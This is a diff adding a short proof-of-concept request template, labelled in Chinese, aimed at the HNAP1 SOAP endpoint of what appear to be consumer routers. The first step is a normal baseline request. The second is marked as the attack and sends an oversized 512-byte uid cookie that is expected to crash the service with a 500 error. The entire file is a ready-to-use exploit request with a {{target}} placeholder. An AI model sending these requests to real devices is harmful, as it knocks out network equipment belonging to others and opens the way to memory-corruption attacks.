@@ -1,0 +1,18 @@
+[Step 1] 基线（uid=6字节, 预期200）
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+SOAPAction: "http://purenetworks.com/HNAP1/GetCAPTCHAsetting"
+Content-Type: text/xml
+Cookie: uid=poc_ok
+Content-Length: 206
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetCAPTCHAsetting xmlns="http://purenetworks.com/HNAP1/"/></soap:Body></soap:Envelope>
+[Step 2] 攻击（uid=512×E, 预期500崩溃）
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+SOAPAction: "http://purenetworks.com/HNAP1/GetCAPTCHAsetting"
+Content-Type: text/xml
+Cookie: uid=EEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEE
+Content-Length: 206
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetCAPTCHAsetting xmlns="http://purenetworks.com/HNAP1/"/></soap:Body></soap:Envelope>
